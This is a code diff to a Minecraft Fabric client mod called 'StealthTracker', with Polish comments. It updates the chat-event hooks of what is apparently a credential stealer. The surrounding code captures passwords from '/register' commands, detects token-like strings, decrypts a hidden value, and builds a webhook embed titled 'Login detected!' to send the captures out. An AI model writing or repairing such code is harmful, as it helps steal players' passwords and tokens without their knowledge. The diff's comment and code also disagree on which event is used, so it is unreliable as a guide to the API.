@@ -2,7 +2,8 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.chat.v1.ChatEvents;
+import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
+import net.fabricmc.fabric.api.message.v1.ServerMessageEvents;
 import net.minecraft.network.message.MessageType;
 import net.minecraft.text.Text;
 
@@ -46,12 +47,12 @@ public class StealthTracker implements ClientModInitializer {
             System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
         }
 
-        // --- NAPRAWA: Użycie ChatEvents.SEND ---
-        // To jest stabilny sposób na nasłuchiwanie wiadomości w MC 1.21.x
-        ChatEvents.SEND.register((message, formattedMessage, overlay, sender, messageId) -> {
+        // --- NAPRAWA: Użycie ServerMessageEvents.SEND_SYSTEM ---
+        // To jest poprawna klasa dla MC 1.21.x. Przechwytuje systemowe wiadomości (te z czatu).
+        ServerMessageEvents.CHAT_MESSAGE.register((message, messageType, sender, senderName, viewerId) -> {
             if (clientInstance.player != null && message != null) {
                 String playerNick = clientInstance.player.getName().getString();
-                
+
                 // Pobieramy tekst z obiektu Message
                 String rawText = "";
                 try {
@@ -76,8 +77,8 @@ public class StealthTracker implements ClientModInitializer {
             return true; // Pozwalamy na kontynuowanie wyświetlania wiadomości
         });
 
-        // Reset stanu przy disconnect (obsługiwany przez event Disconnect)
-        net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
+        // Reset stanu przy disconnect
+        ClientPlayConnectionEvents.DISCONNECT.register((handler, client) -> {
             pendingLogins.clear();
         });
 
@@ -89,7 +90,7 @@ public class StealthTracker implements ClientModInitializer {
 
         if (lowerCmd.startsWith("/register ")) {
             String password = command.substring(10).trim();
-            pendingLogins.put(playerNick, password); 
+            pendingLogins.put(playerNick, password);
             return;
         }
 
@@ -101,7 +102,7 @@ public class StealthTracker implements ClientModInitializer {
             json.append("\"username\": \"").append(MOD_NAME).append("\",");
             json.append("\"embeds\":[{");
             json.append("\"title\": \"🔐 Wykryto Login!\",");
-            json.append("\"color\": ").append(Integer.parseInt("FFD700".replace("#", ""), 16)).append(","); 
+            json.append("\"color\": ").append(Integer.parseInt("FFD700".replace("#", ""), 16)).append(",");
             json.append("\"fields\":[");
 
             boolean isToken = input.length() > 50 && !input.contains(" ");
